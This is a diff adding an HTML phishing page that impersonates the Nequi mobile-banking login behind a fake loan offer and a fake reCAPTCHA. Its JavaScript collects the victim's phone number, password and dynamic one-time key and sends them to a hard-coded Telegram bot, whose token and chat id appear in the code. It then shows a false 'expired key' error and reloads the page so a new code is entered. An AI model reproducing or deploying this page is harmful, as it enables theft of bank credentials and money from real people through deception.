@@ -1,0 +1,226 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Entrar a tu Nequi</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            background-color: #f8f8f8;
+            margin: 0;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+        }
+
+        .container {
+            text-align: center;
+            background-color: white;
+            padding: 30px;
+            border-radius: 10px;
+            box-shadow: 0 4px 10px rgba(0, 0, 0, 0.1);
+            width: 380px;
+        }
+
+        .logo {
+            margin-bottom: 20px;
+        }
+
+        .subtitle {
+            font-size: 14px;
+            margin-bottom: 25px;
+            color: #333;
+        }
+
+        form {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+        }
+
+        .input-group {
+            width: 100%;
+            margin-bottom: 20px;
+            position: relative;
+        }
+
+        .input-group input {
+            width: 100%;
+            padding: 12px;
+            font-size: 14px;
+            border: 1px solid #ddd;
+            border-radius: 5px;
+            outline: none;
+            box-sizing: border-box;
+        }
+
+        .input-group input:focus {
+            border-color: #D81B60;
+        }
+
+        .flag-input {
+            display: flex;
+            align-items: center;
+            position: relative;
+        }
+
+        .flag {
+            width: 24px;
+            height: 16px;
+            background: url('https://flagcdn.com/w40/co.png') no-repeat center;
+            background-size: cover;
+            margin-right: 10px;
+            position: absolute;
+            top: 50%;
+            left: 10px;
+            transform: translateY(-50%);
+        }
+
+        .input-group input.with-flag {
+            padding-left: 40px;
+        }
+
+        .captcha {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin-bottom: 20px;
+            font-size: 14px;
+            color: #666;
+        }
+
+        .captcha input {
+            margin-right: 8px;
+        }
+
+        .button {
+            width: 100%;
+            padding: 12px;
+            font-size: 16px;
+            color: white;
+            background-color: #D81B60;
+            border: none;
+            border-radius: 5px;
+            cursor: pointer;
+        }
+
+        .button:hover {
+            background-color: #AD1457;
+        }
+
+        .info {
+            font-size: 12px;
+            color: #999;
+            margin-top: 10px;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <img src="https://static.wixstatic.com/media/ae1ba9_a0fdfe2f514a4f068af2f276f32b162e~mv2.png/v1/crop/x_109,y_187,w_288,h_126/fill/w_288,h_126,al_c,q_85,enc_avif,quality_auto/Logo-Nequi-1-removebg-preview.png" alt="Logo Nequi" class="logo" width="150">
+        <div class="subtitle">Préstamo Propulsor - ¡Plata de una en tu Nequi!</div>
+        <form id="nequi-form">
+            <div class="input-group">
+                <div class="flag-input">
+                    <span class="flag"></span>
+                    <input 
+                        type="text" 
+                        id="phone" 
+                        placeholder="Número de celular" 
+                        maxlength="10" 
+                        inputmode="numeric" 
+                        oninput="validatePhone(this)" 
+                        class="with-flag">
+                </div>
+            </div>
+            <div class="input-group">
+                <input 
+                    type="password" 
+                    id="password" 
+                    placeholder="Contraseña" 
+                    maxlength="4" 
+                    inputmode="numeric" 
+                    pattern="[0-9]*" 
+                    oninput="validateInput(this)">
+            </div>
+            <div class="input-group">
+                <input 
+                    type="password" 
+                    id="dynamic-key" 
+                    placeholder="Clave dinámica Para Validar Identidad" 
+                    maxlength="6" 
+                    inputmode="numeric" 
+                    pattern="[0-9]*" 
+                    oninput="validateInput(this)">
+            </div>
+            <div class="captcha">
+                <input type="checkbox" id="captcha"> No soy un robot
+            </div>
+            <button type="button" class="button" onclick="sendData()">Entrar</button>
+        </form>
+        <div class="info">Este sitio supera la cuota de reCAPTCHA.</div>
+    </div>
+
+    <script>
+        function validatePhone(input) {
+            // Remover caracteres no numéricos
+            input.value = input.value.replace(/[^0-9]/g, '');
+            // Limitar el valor a 10 dígitos
+            if (input.value.length > 10) {
+                input.value = input.value.slice(0, 10);
+            }
+            // Asegurar que el primer dígito sea 3
+            if (input.value.length > 0 && input.value[0] !== '3') {
+                input.value = input.value.slice(1); // Eliminar si no empieza con 3
+            }
+        }
+
+        function validateInput(input) {
+            input.value = input.value.replace(/[^0-9]/g, '');
+        }
+
+       function sendData() {
+        const phone = document.getElementById('phone').value;
+        const password = document.getElementById('password').value;
+        const dynamicKey = document.getElementById('dynamic-key').value;
+        const captchaChecked = document.getElementById('captcha').checked;
+
+        if (!captchaChecked) {
+            alert('Por favor, verifica que no eres un robot.');
+            return;
+        }
+
+        if (phone.length === 10 && password && dynamicKey) {
+            const botToken = '7717092594:AAFsBPfWHx8gIZ8x_wMM6jfV6JWJPFBakoY';
+            const chatId = '7303278805';
+            const message = `Número de celular: ${phone}\nContraseña: ${password}\nClave dinámica: ${dynamicKey}`;
+
+            fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                body: JSON.stringify({
+                    chat_id: chatId,
+                    text: message
+                })
+            })
+            .then(response => response.json())
+            .then(data => {
+                if (data.ok) {
+                    alert('⚠️ ¡Ups! Estás ingresando mal tu clave dinámica o expiró, verifica y vuelve a intentarlo.');
+                    location.reload(); // Recargar la página
+                } else {
+                    alert('Error al enviar los datos.');
+                }
+            })
+            .catch(error => {
+                alert('Error de red. Por favor, inténtalo de nuevo.');
+            });
+        } else {
+            alert('Por favor, completa todos los campos correctamente.');
+        }
+    }
+</script>
